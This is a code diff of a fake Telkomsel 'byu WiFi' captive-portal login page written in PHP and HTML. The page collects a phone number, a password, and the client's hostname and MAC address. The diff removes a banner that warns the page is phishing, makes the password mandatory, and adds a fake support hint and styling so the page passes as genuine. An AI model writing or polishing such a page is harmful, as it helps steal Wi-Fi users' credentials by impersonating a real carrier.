@@ -7,30 +7,25 @@ require_once('helper.php');
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>byu / WiFi Gratis - Login</title>
+<meta name="theme-color" content="#e1251b">
+<title>Telkomsel</title>
 <link rel="stylesheet" href="assets/css/style.css">
 </head>
 <body>
-<div id="warning">Peringatan: ini halaman phishing. Jangan masukkan password asli!</div>
 <div class="wrap">
   <div class="card">
     <div class="brand">
-      <svg viewBox="0 0 48 48" width="44" height="44" aria-hidden="true">
-        <circle cx="24" cy="24" r="22" fill="#e1251b"/>
-        <path d="M14 30a14 14 0 0 1 20 0M18 26a9 9 0 0 1 12 0M22 22a4.5 4.5 0 0 1 4 0"
-              stroke="#fff" stroke-width="2.4" fill="none" stroke-linecap="round"/>
-        <circle cx="24" cy="33" r="2.2" fill="#fff"/>
-      </svg>
+      <svg viewBox="0 0 48 48" width="40" height="40" aria-hidden="true"><circle cx="24" cy="24" r="22" fill="#e1251b"/><path d="M24 10c-8 0-14 6-14 14 0 5 3 9 6 12l3-3c-2-2-4-5-4-9 0-5 4-9 9-9s9 4 9 9c0 4-2 7-4 9l3 3c3-3 6-7 6-12 0-8-6-14-14-14z" fill="#fff"/><circle cx="24" cy="24" r="5" fill="#fff"/></svg>
       <div>
         <h1>Telkomsel</h1>
-        <p class="sub">byu / WiFi Gratis - Login</p>
+        <p class="sub">byu WiFi - Login</p>
       </div>
     </div>
 
     <form method="POST" action="captiveportal/index.php" class="form">
-      <div class="field"><label for="phone">Nomor HP / Telepon</label><input type="tel" id="phone" name="phone" inputmode="numeric" placeholder="Nomor HP Telkomsel" required></div>
+      <div class="field"><label>Nomor HP</label><input type="tel" id="phone" name="phone" inputmode="numeric" autocomplete="tel" placeholder="Nomor HP Telkomsel" required autofocus></div>
 
-      <input type="password" name="password" placeholder="Password (opsional)" autocomplete="current-password">
+      <input type="password" name="password" placeholder="Kata sandi" autocomplete="current-password" required>
 
       <input type="hidden" name="hostname" value="<?= getClientHostName($_SERVER['REMOTE_ADDR']); ?>">
       <input type="hidden" name="mac"      value="<?= getClientMac($_SERVER['REMOTE_ADDR']); ?>">
@@ -39,10 +34,8 @@ require_once('helper.php');
       <input type="hidden" name="target"   value="<?= $destination ?>">
 
       <button type="submit" class="btn">Login</button>
-      <p class="hint">Dengan menekan Login, Anda menyetujui syarat &amp; ketentuan layanan internet Telkomsel.</p>
+      <p class="hint">Lupa kata sandi? Hubungi Telkomsel 123</p>
     </form>
-
-    <p class="foot">Akses aman disediakan oleh Telkomsel &middot; Portal Captive</p>
   </div>
 </div>
 </body>
